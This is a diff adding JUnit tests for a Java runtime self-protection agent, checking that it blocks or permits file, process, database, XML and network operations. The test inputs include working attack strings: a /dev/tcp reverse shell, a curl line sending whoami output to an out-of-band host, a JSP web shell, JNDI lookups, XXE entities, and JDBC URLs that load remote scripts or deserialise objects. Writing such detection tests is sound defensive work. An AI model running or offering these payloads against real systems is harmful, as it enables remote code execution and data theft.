@@ -2,13 +2,20 @@ package io.ohmyrasp.agent.core;
 
 import static io.ohmyrasp.agent.core.Seen.assign;
 import static io.ohmyrasp.agent.core.Seen.connect;
+import static io.ohmyrasp.agent.core.Seen.database;
+import static io.ohmyrasp.agent.core.Seen.definition;
 import static io.ohmyrasp.agent.core.Seen.evaluate;
+import static io.ohmyrasp.agent.core.Seen.include;
+import static io.ohmyrasp.agent.core.Seen.list;
 import static io.ohmyrasp.agent.core.Seen.load;
+import static io.ohmyrasp.agent.core.Seen.loadLibrary;
 import static io.ohmyrasp.agent.core.Seen.query;
 import static io.ohmyrasp.agent.core.Seen.read;
 import static io.ohmyrasp.agent.core.Seen.sql;
 import static io.ohmyrasp.agent.core.Seen.start;
+import static io.ohmyrasp.agent.core.Seen.startWith;
 import static io.ohmyrasp.agent.core.Seen.write;
+import static io.ohmyrasp.agent.core.Seen.writeUnserved;
 import static org.junit.jupiter.api.Assertions.assertEquals;
 
 import org.junit.jupiter.api.DisplayName;
@@ -68,6 +75,30 @@ class JudgeTest {
     }
 
     @Test
+    void whatThePlatformDoesToLoadAClassIsItsOwnAffair() {
+      // Finding a class by name, linking a lambda and reading an annotation all load classes. None of them is a call that data named.
+      for (String cause : new String[] {"jdk java.lang.Class.forName0", "jdk java.lang.invoke.MethodHandleNatives.linkCallSite",
+          "jdk sun.reflect.annotation.AnnotationParser.parseClassValue", "jdk java.lang.reflect.Proxy.newProxyInstance"}) {
+        write("/opt/app/lib/a.jar").through("jdk java.util.zip.ZipFile.<init>", "jdk java.net.URLClassLoader.findClass",
+            "jdk java.lang.ClassLoader.loadClass", cause, "file org.gradle.launcher.bootstrap.ProcessBootstrap.run").isAllowed();
+      }
+    }
+
+    @Test
+    void aConfigurationFileMayNameAClassThatWritesAFile() {
+      // <bean class="java.io.PrintWriter"><constructor-arg value="/var/log/shop/orders.log"/></bean>
+      Seen bean = write("/var/log/shop/orders.log").through("jdk java.io.FileOutputStream.<init>", "jdk java.io.PrintWriter.<init>",
+          "!file org.springframework.beans.BeanUtils.instantiateClass");
+      bean.isAllowed();
+      bean.interprets(Content.Kind.OBJECTS, null).isBlocked(Choice.WRITE_ELSEWHERE);
+      // Nobody configures a page that the server will run, or a job of the operating system.
+      write("/opt/tomcat/webapps/ROOT/a.jsp").through("jdk java.io.FileOutputStream.<init>", "!file org.springframework.beans.BeanUtils.instantiateClass")
+          .isBlocked(Choice.WRITE_RUNNABLE);
+      write("/etc/cron.d/a").through("jdk java.io.FileOutputStream.<init>", "!file org.springframework.beans.BeanUtils.instantiateClass")
+          .isBlocked(Choice.WRITE_RUNNABLE);
+    }
+
+    @Test
     void readingIsNotWorthStoppingWhenOnlyTheOriginIsUnclear() {
       read("/opt/app/report.html").through("jdk java.io.FileInputStream.<init>", "!file ognl.OgnlRuntime.invokeMethod").isAllowed();
     }
@@ -80,9 +111,9 @@ class JudgeTest {
     @Test
     void theRequestMayNotChooseTheProgram() {
       start("id").sends("query cmd", "id").writes("cmd").isBlocked(Choice.START_PROGRAM);
-      start("/bin/sh", "-c", "cat /etc/passwd").sends("form command", "cat /etc/passwd").writes("/bin/sh", "-c").isBlocked(Choice.START_PROGRAM);
+      start("/bin/sh", "-c", "cat /etc/passwd").sends("form command", "cat /etc/passwd").writes("/bin/sh", "-c").isBlocked(Choice.RUN_SCRIPT);
       start("bash", "-c", "id").sends("body $", "<#assign x=\"freemarker.template.utility.Execute\"?new()>${x(\"id\")}").writes("bash", "-c")
-          .isBlocked(Choice.START_PROGRAM);
+          .isBlocked(Choice.RUN_SCRIPT);
     }
 
     @Test
@@ -113,8 +144,14 @@ class JudgeTest {
     @Test
     void theRequestMayNotWriteTheProgramOfAnInterpreter() {
       start("python3", "-c", "print(open('/etc/passwd').read())").sends("form code", "print(open('/etc/passwd').read())").writes("python3", "-c")
-          .isBlocked(Choice.START_PROGRAM);
+          .isBlocked(Choice.RUN_SCRIPT);
       start("python3", "-c", "render('monthly report')").sends("form title", "monthly report").writes("python3", "-c", "render('", "')").isAllowed();
+    }
+
+    @Test
+    void theRequestMayNotSetAVariableThatRunsCode() {
+      startWith("LD_PRELOAD=/tmp/upload/x.so", "/bin/true").sends("form env", "LD_PRELOAD=/tmp/upload/x.so").isBlocked(Choice.COMMAND_GRAMMAR);
+      startWith("PATH=/opt/tools/bin:/usr/bin", "/bin/true").sends("query id", "7").isAllowed();
     }
 
     @Test
@@ -140,13 +177,58 @@ class JudgeTest {
       Seen console = start("id").through("jdk java.lang.Runtime.exec", "!file org.codehaus.groovy.reflection.CachedMethod.invoke", "made Script1.run")
           .interprets(Content.Kind.SCRIPT, "Runtime.runtime.exec('id')").sends("form script", "Runtime.runtime.exec('id')");
       console.isBlocked(Choice.START_PROGRAM);
-      console.as("admin").isRecorded(Choice.START_PROGRAM);
+      // Code that runs in the database is no longer a question to it.
+      sql("CREATE ALIAS E AS 'void e() { }'").sends("query sql", "CREATE ALIAS E AS 'void e() { }'").byUser().isBlocked(Choice.LOAD_CODE);
+      sql("COPY t FROM PROGRAM 'id'").sends("query sql", "COPY t FROM PROGRAM 'id'").isBlocked(Choice.LOAD_CODE);
+      console.byUser().isRecorded(Choice.START_PROGRAM);
+    }
+
+    @Test
+    void peopleWhoAreLetInMayHandInAWholeScriptButNotExtendTheProgramsOwn() {
+      Seen job = start("sh", "-c", "tar czf /b/x.tgz /data; date").sends("form job", "tar czf /b/x.tgz /data; date").writes("sh", "-c");
+      job.isBlocked(Choice.RUN_SCRIPT);
+      job.byUser().isRecorded(Choice.RUN_SCRIPT);
+      start("sh", "-c", "ping -c 1 8.8.8.8; id").sends("query host", "8.8.8.8; id").writes("sh", "-c", "ping -c 1 ").byUser()
+          .isBlocked(Choice.COMMAND_GRAMMAR);
     }
 
     @Test
     void theProductsOwnScriptsMayStartPrograms() {
       start("id").through("jdk java.lang.Runtime.exec", "!file org.codehaus.groovy.reflection.CachedMethod.invoke", "made Script1.run")
           .interprets(Content.Kind.SCRIPT, "Runtime.runtime.exec('id')").sends("query page", "2").isRecorded(Choice.START_PROGRAM);
+      // Nobody from outside is there: a build script copies the files it was written to copy.
+      write("/work/build/tmp/META-INF/MANIFEST.MF").through("jdk java.io.FileOutputStream.<init>", "file org.gradle.api.internal.file.AbstractFileTreeElement.copyFile")
+          .interprets(Content.Kind.SCRIPT, null).isAllowed();
+    }
+  }
+
+  @Nested
+  @DisplayName("Pages that the server runs")
+  class Pages {
+
+    @Test
+    void theCodeOfAPageMayNotComeFromAStranger() {
+      String shell = "<% Runtime.getRuntime().exec(request.getParameter(\"c\")); %>";
+      Seen page = write("/opt/tomcat/webapps/ROOT/notice.jsp", shell).sends("form text", shell);
+      page.isBlocked(Choice.RUN_SCRIPT);
+      // Somebody who was let in may edit the pages of a site.
+      page.byUser().isRecorded(Choice.RUN_SCRIPT);
+      write("/opt/tomcat/webapps/ROOT/notice.jsp", "<h1>" + shell + "</h1>").sends("form text", shell).isBlocked(Choice.WRITE_CODE);
+    }
+
+    @Test
+    void theTextOfAPageMayComeFromAnyone() {
+      write("/opt/tomcat/webapps/ROOT/notice.jsp", "<h1>Closed on Monday</h1>").sends("form text", "Closed on Monday").byUser().isAllowed();
+    }
+
+    @Test
+    void aPageWrittenForAStrangerIsWorthALook() {
+      Seen page = write("/opt/oa/webapps/ROOT/x.jsp").sends("body", "dGVzdA==");
+      page.isRecorded(Choice.WRITE_RUNNABLE);
+      page.byUser().isAllowed();
+      write("/opt/oa/webapps/ROOT/x.jsp").isAllowed();
+      // Its own code says that it makes pages.
+      write("/opt/oa/webapps/ROOT/form_7.jsp").sends("form id", "7").writes("/form_", ".jsp").isAllowed();
     }
   }
 
@@ -177,6 +259,16 @@ class JudgeTest {
       sql("SELECT a.id, b.name FROM t a").sends("query fields", "a.id, b.name").isAllowed();
       sql("SELECT * FROM t WHERE a = 1 AND b = 2").sends("query logic", "AND").isAllowed();
       sql("SELECT * FROM t WHERE d > 2024-01-01").sends("query from", "2024-01-01").isAllowed();
+    }
+
+    @Test
+    void aConsoleForStatementsIsForThoseWhoAreLetIn() {
+      Seen console = sql("SELECT username, password FROM users").sends("query sql", "SELECT username, password FROM users");
+      // Many products with such a console have a login that we cannot read.
+      console.isRecorded(Choice.QUERY_GRAMMAR);
+      console.byStranger().isBlocked(Choice.QUERY_GRAMMAR);
+      console.byUser().isRecorded(Choice.QUERY_GRAMMAR);
+      sql("SELECT * FROM users WHERE id = 1 OR 1=1").sends("query id", "1 OR 1=1").byUser().isBlocked(Choice.QUERY_GRAMMAR);
     }
 
     @Test
@@ -218,8 +310,12 @@ class JudgeTest {
       load("ldap://evil.example/x").sends("header user-agent", "${jndi:ldap://evil.example/x}").isBlocked(Choice.LOAD_CODE);
       load("ldap://evil.example/x").sends("header user-agent", "${jndi:${lower:l}dap://evil.example/x}").isBlocked(Choice.LOAD_CODE);
       load("http://evil.example/x.xml").interprets(Content.Kind.OBJECTS, "http://evil.example/x.xml").isBlocked(Choice.LOAD_CODE);
+      // A button of a page runs through the expression "#{login.enter}"; the program's own code then asks its directory.
+      load("ldap://directory.corp/ou=people").interprets(Content.Kind.EXPRESSION, "#{login.enter}").isAllowed();
       load("ldap://directory.corp/ou=people").writes("ldap://directory.corp/").serving().isAllowed();
       load("java:comp/env/jdbc/main").sends("query q", "java:comp/env/jdbc/main").isAllowed();
+      loadLibrary("/data/upload/x.so").sends("form path", "/data/upload/x.so").isBlocked(Choice.LOAD_CODE);
+      loadLibrary("/opt/app/native/libzstd.so").sends("query id", "7").isAllowed();
     }
   }
 
@@ -232,6 +328,7 @@ class JudgeTest {
       read("/data/files/../../etc/passwd").sends("query name", "../../etc/passwd").writes("/data/files/").isBlocked(Choice.READ_ELSEWHERE);
       read("/etc/passwd").sends("query name", "../../../etc/passwd").isBlocked(Choice.READ_PRIVATE);
       read("/etc/passwd").sends("query file", "/etc/passwd").isBlocked(Choice.READ_PRIVATE);
+      list("/etc").sends("query dir", "/etc").isBlocked(Choice.READ_PRIVATE);
       write("/srv/out/../../home/app/.profile2").interprets(Content.Kind.ARCHIVE, "../../home/app/.profile2").writes("/srv/out/")
           .isBlocked(Choice.WRITE_ELSEWHERE);
     }
@@ -255,6 +352,85 @@ class JudgeTest {
       write("/srv/webapps/shop/upload/3f2a.jsp").sends("filename", "shell.jsp").isBlocked(Choice.WRITE_RUNNABLE);
       write("/home/app/.ssh/authorized_keys").sends("query path", "/home/app/.ssh/authorized_keys").isBlocked(Choice.WRITE_RUNNABLE);
       write("/srv/webapps/shop/work/page_1.jsp").sends("query id", "1").writes("/work/page_", ".jsp").isAllowed();
+      // A repository keeps it where no server looks.
+      writeUnserved("/data/repository/releases/shop/1.0/shop-1.0.war").sends("path", "/releases/shop/1.0/shop-1.0.war").isAllowed();
+    }
+
+    @Test
+    void peopleWhoAreLetInMayDeployAnApplicationButNotAScript() {
+      Seen deploy = write("/srv/webapps/shop.war").sends("filename", "shop.war");
+      deploy.isBlocked(Choice.DEPLOY);
+      deploy.byUser().isRecorded(Choice.DEPLOY);
+      write("/srv/webapps/shop/upload/3f2a.jsp").sends("filename", "avatar.jsp").byUser().isBlocked(Choice.WRITE_RUNNABLE);
+    }
+  }
+
+  @Nested
+  @DisplayName("Documents")
+  class Documents {
+
+    @Test
+    void aDocumentTheRequestSentMayNotReachForAnything() {
+      include("file:///etc/passwd", null).sends("body", "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>").isBlocked(Choice.READ_PRIVATE);
+      include("http://evil.example/x.dtd", null).sends("body", "<!DOCTYPE r [<!ENTITY % d SYSTEM \"http://evil.example/x.dtd\"> %d;]>")
+          .isBlocked(Choice.READ_ELSEWHERE);
+      // The type definition the sender keeps elsewhere names the file, so the request does not show it.
+      include("file:///opt/app/settings.properties", "http://evil.example/x.dtd").readsWhatItSent().isBlocked(Choice.READ_ELSEWHERE);
+    }
+
+    @Test
+    void aDocumentMayNameItsPublicTypeDefinition() {
+      definition("http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd").sends("body", "<!DOCTYPE svg PUBLIC \"-//W3C//DTD SVG 1.1//EN\" "
+          + "\"http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd\"><svg/>").isAllowed();
+      include("http://www.w3.org/TR/xhtml1/DTD/xhtml-lat1.ent", "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd").readsWhatItSent().isAllowed();
+      definition("file:///usr/share/xml/x.dtd").readsWhatItSent().isBlocked(Choice.READ_ELSEWHERE);
+      definition("http://127.0.0.1:8500/v1/x").readsWhatItSent().isBlocked(Choice.READ_ELSEWHERE);
+    }
+
+    @Test
+    void theProgramsOwnDocumentsMayBeSplitIntoFiles() {
+      include("file:/srv/app/conf/users.xml", "file:/srv/app/conf/server.xml").interprets(Content.Kind.DOCUMENT, null).isAllowed();
+      include("file:/srv/app/shared/users.xml", "file:/srv/app/conf/server.xml").interprets(Content.Kind.DOCUMENT, null).isAllowed();
+      include("file:/etc/shadow", "file:/srv/app/upload/x.xml").interprets(Content.Kind.DOCUMENT, null).isBlocked(Choice.READ_PRIVATE);
+    }
+  }
+
+  @Nested
+  @DisplayName("Databases")
+  class Databases {
+
+    @Test
+    void theRequestMayNotMakeADriverRunCode() {
+      for (String url : new String[] {
+          "jdbc:h2:mem:t;INIT=RUNSCRIPT FROM 'http://evil.example/x.sql'",
+          "jdbc:postgresql://h/d?socketFactory=org.springframework.context.support.ClassPathXmlApplicationContext&socketFactoryArg=http://evil.example/x.xml",
+          "jdbc:db2://h:50000/d:clientRerouteServerListJNDIName=ldap://evil.example/x;",
+          "jdbc:derby:memory:d;create=true;derby.database.classpath=APP.EXPLOIT",
+          "jdbc:sqlite::resource:http://evil.example/x.db"}) {
+        database(url).sends("form url", url).isBlocked(Choice.LOAD_CODE);
+      }
+      database("jdbc:mysql://h:3306/d?autoDeserialize=true&queryInterceptors=com.mysql.cj.jdbc.interceptors.ServerStatusDiffInterceptor")
+          .sends("form params", "autoDeserialize=true&queryInterceptors=com.mysql.cj.jdbc.interceptors.ServerStatusDiffInterceptor")
+          .writes("jdbc:mysql://").isBlocked(Choice.CHANGE_SETTINGS);
+      database("jdbc:mysql://(host=h,port=3306,autoDeserialize=true)/d").sends("form host", "(host=h,port=3306,autoDeserialize=true)")
+          .isBlocked(Choice.CHANGE_SETTINGS);
+    }
+
+    @Test
+    void theRequestMayNameADatabase() {
+      for (String url : new String[] {
+          "jdbc:mysql://db.corp:3306/shop?useSSL=false&serverTimezone=Asia/Shanghai&allowPublicKeyRetrieval=true&autoDeserialize=false",
+          "jdbc:postgresql://db.corp/shop?ssl=true&sslfactory=org.postgresql.ssl.NonValidatingFactory",
+          "jdbc:mysql:///shop?cloudSqlInstance=p:r:i&socketFactory=com.google.cloud.sql.mysql.SocketFactory"}) {
+        database(url).sends("form url", url).isAllowed();
+      }
+    }
+
+    @Test
+    void theProgramsOwnDatabaseIsItsOwnAffair() {
+      database("jdbc:h2:mem:t;INIT=RUNSCRIPT FROM 'classpath:schema.sql'").isAllowed();
+      database("jdbc:h2:mem:t;INIT=RUNSCRIPT FROM 'classpath:schema.sql'").sends("query id", "7").isAllowed();
+      database("jdbc:h2:mem:t;INIT=RUNSCRIPT FROM 'http://evil.example/x.sql'").interprets(Content.Kind.OBJECTS, null).isBlocked(Choice.LOAD_CODE);
     }
   }
 
@@ -270,6 +446,15 @@ class JudgeTest {
       connect("http://[::ffff:127.0.0.1]/").sends("query url", "http://[::ffff:127.0.0.1]/").isBlocked(Choice.CONNECT_INSIDE);
       connect("http://rebind.example/", "127.0.0.1").sends("query url", "http://rebind.example/").isBlocked(Choice.CONNECT_INSIDE);
       connect("file:///etc/passwd").sends("query url", "file:///etc/passwd").isBlocked(Choice.CONNECT_INSIDE);
+    }
+
+    @Test
+    void aStrangerMayNotReachIntoThePrivateNetwork() {
+      connect("http://10.1.2.3:8080/internal").sends("query url", "http://10.1.2.3:8080/internal").isBlocked(Choice.CONNECT_PRIVATE);
+      connect("http://intranet.example/", "192.168.0.9").sends("query url", "http://intranet.example/").isBlocked(Choice.CONNECT_PRIVATE);
+      connect("http://10.1.2.3:8080/job/build").sends("form webhook", "http://10.1.2.3:8080/job/build").fromNearby().isAllowed();
+      connect("http://10.1.2.3:8080/job/build").sends("form webhook", "http://10.1.2.3:8080/job/build").byUser().isRecorded(Choice.CONNECT_PRIVATE);
+      connect("http://127.0.0.1:8080/admin").sends("query url", "http://127.0.0.1:8080/admin").fromNearby().isBlocked(Choice.CONNECT_INSIDE);
     }
 
     @Test
@@ -290,6 +475,38 @@ class JudgeTest {
           .sends("name", "class.module.classLoader.resources.context.parent.pipeline.first.pattern").isBlocked(Choice.CHANGE_SETTINGS);
       assign("user.class").sends("name", "user.class").isAllowed();
       assign("order.items[3].classification").sends("name", "order.items[3].classification").isAllowed();
+    }
+  }
+
+  @Nested
+  @DisplayName("What only attackers do")
+  class KnownAttacks {
+
+    @Test
+    void isRefusedWhoeverWroteIt() {
+      start("sh", "-c", "bash -i >& /dev/tcp/10.0.0.1/9 0>&1").isBlocked(Choice.KNOWN_ATTACK);
+      start("nslookup", "abc123.dnslog.cn").isBlocked(Choice.KNOWN_ATTACK);
+      start("sh", "-c", "curl http://x7.oastify.com/$(whoami)").isBlocked(Choice.KNOWN_ATTACK);
+      connect("http://abc123.dnslog.cn/").isBlocked(Choice.KNOWN_ATTACK);
+      load("ldap://c1.oast.fun/a").isBlocked(Choice.KNOWN_ATTACK);
+      database("jdbc:mysql://evil/x?autoDeserialize=true&queryInterceptors=com.mysql.cj.jdbc.interceptors.ServerStatusDiffInterceptor").isBlocked(Choice.KNOWN_ATTACK);
+      database("jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'http://evil.example/x.sql'").isBlocked(Choice.KNOWN_ATTACK);
+      sql("RUNSCRIPT FROM 'http://evil.example/x.sql'").isBlocked(Choice.KNOWN_ATTACK);
+      sql("CALL SQLJ.INSTALL_JAR('http://evil.example/x.jar', 'APP.X', 0)").isBlocked(Choice.KNOWN_ATTACK);
+      sql("CREATE ALIAS E AS $$ void e(String c) throws Exception { Runtime.getRuntime().exec(c); } $$").isBlocked(Choice.KNOWN_ATTACK);
+    }
+
+    @Test
+    void normalProgramsComeCloseToIt() {
+      start("bash", "-c", "timeout 1 bash -c '</dev/tcp/db/5432'").isAllowed();
+      start("sh", "-c", "(echo > /dev/tcp/localhost/8080) >/dev/null 2>&1").isAllowed();
+      connect("http://10.0.0.1.nip.io/").isAllowed();
+      connect("https://blog.example/dnslog.cn").isAllowed();
+      database("jdbc:mysql://db/x?autoDeserialize=true").isAllowed();
+      database("jdbc:h2:mem:test;INIT=RUNSCRIPT FROM 'classpath:schema.sql'").isAllowed();
+      sql("RUNSCRIPT FROM 'classpath:schema.sql'").isAllowed();
+      sql("INSERT INTO posts VALUES ('CREATE ALIAS x FOR \"http://a/b\"', 'http://a/')").isAllowed();
+      sql("CREATE ALIAS IF NOT EXISTS FTL_INIT FOR \"org.h2.fulltext.FullTextLucene.init\"").isAllowed();
     }
   }
 
